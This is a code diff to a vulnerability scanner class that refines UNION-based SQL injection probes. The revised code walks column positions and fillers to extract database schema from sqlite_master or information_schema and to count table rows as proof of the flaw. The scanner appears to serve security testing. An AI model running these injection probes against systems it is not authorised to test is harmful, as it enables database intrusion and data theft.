@@ -818,29 +818,54 @@ class ColdProofScanner(BaseScanner):
                 return
         path = urlparse(url).path
         # Schema extraction (SQLite first, then information_schema):
-        # the schema expression occupies the reflecting position only.
+        # the schema expression occupies one position at a time,
+        # starting at the reflecting position. A position that
+        # reflects a short marker can still 500 on schema text --
+        # handlers that transform name/description-like columns
+        # (i18n lookup, truncation, templating) may throw on long
+        # DDL there while a plain string/numeric column passes it
+        # through -- so walk positions until one returns the schema.
+        # A source the database says does not exist is dead after
+        # one probe; other errors keep the position walk going.
         schema_body = ""
         schema_url = ""
         schema_status = 0
         schema_source = ""
-        for expr, source in (
-                (f"'{_UNION_MARKER}:'||sql", "sqlite_master"),
-                (f"CONCAT('{_UNION_MARKER}:',table_name)",
-                 "information_schema.tables")):
-            cols = [filler] * count
-            cols[position] = expr
-            probe_url, status, body = await self._union_probe(
-                session, url, param,
-                f"{shape} UNION SELECT {','.join(cols)} "
-                f"FROM {source}-- ")
-            if status == 200 and (
-                    "CREATE TABLE" in body if source == "sqlite_master"
-                    else re.search(_UNION_MARKER + r":[A-Za-z_]\w*",
-                                   body)):
-                schema_url, schema_status, schema_body = \
-                    probe_url, status, body
-                schema_source = source
+        positions = [position] + [p for p in
+                                  ([p for p in (1, 2) if p < count] +
+                                   list(range(3, count)) + [0])
+                                  if p != position]
+        fillers = [filler] + (["'[]'"] if filler == "NULL" else [])
+        for cand_filler in fillers:
+            if schema_body:
                 break
+            for expr, source in (
+                    (f"'{_UNION_MARKER}:'||sql", "sqlite_master"),
+                    (f"CONCAT('{_UNION_MARKER}:',table_name)",
+                     "information_schema.tables")):
+                if schema_body:
+                    break
+                for pos in positions:
+                    cols = [cand_filler] * count
+                    cols[pos] = expr
+                    probe_url, status, body = await self._union_probe(
+                        session, url, param,
+                        f"{shape} UNION SELECT {','.join(cols)} "
+                        f"FROM {source}-- ")
+                    if status == 200 and (
+                            "CREATE TABLE" in body
+                            if source == "sqlite_master"
+                            else re.search(
+                                _UNION_MARKER + r":[A-Za-z_]\w*", body)):
+                        schema_url, schema_status, schema_body = \
+                            probe_url, status, body
+                        schema_source = source
+                        position, filler = pos, cand_filler
+                        break
+                    if re.search(r"no such table|doesn'?t exist|"
+                                 r"does not exist|unknown table",
+                                 body or "", re.IGNORECASE):
+                        break  # source dead on this dialect
         if not schema_body:
             return
         tables = sorted(set(re.findall(
@@ -908,15 +933,22 @@ class ColdProofScanner(BaseScanner):
         count_expr = (f"'{_UNION_MARKER}:'||COUNT(*)"
                       if schema_source == "sqlite_master"
                       else f"CONCAT('{_UNION_MARKER}:',COUNT(*))")
-        cols = [filler] * count
-        cols[position] = count_expr
-        probe_url, status, body = await self._union_probe(
-            session, url, param,
-            f"{shape} UNION SELECT {','.join(cols)} "
-            f"FROM {table}-- ")
-        if status != 200:
-            return
-        m = re.search(_UNION_MARKER + r":(\d+)", body)
+        # Schema position first; walk the rest only if the count
+        # row does not come back there.
+        probe_url, status, body, m = "", 0, "", None
+        for pos in [position] + [p for p in positions
+                                 if p != position]:
+            cols = [filler] * count
+            cols[pos] = count_expr
+            probe_url, status, body = await self._union_probe(
+                session, url, param,
+                f"{shape} UNION SELECT {','.join(cols)} "
+                f"FROM {table}-- ")
+            if status == 200:
+                m = re.search(_UNION_MARKER + r":(\d+)", body)
+                if m:
+                    position = pos
+                    break
         if not m:
             return
         rows = int(m.group(1))
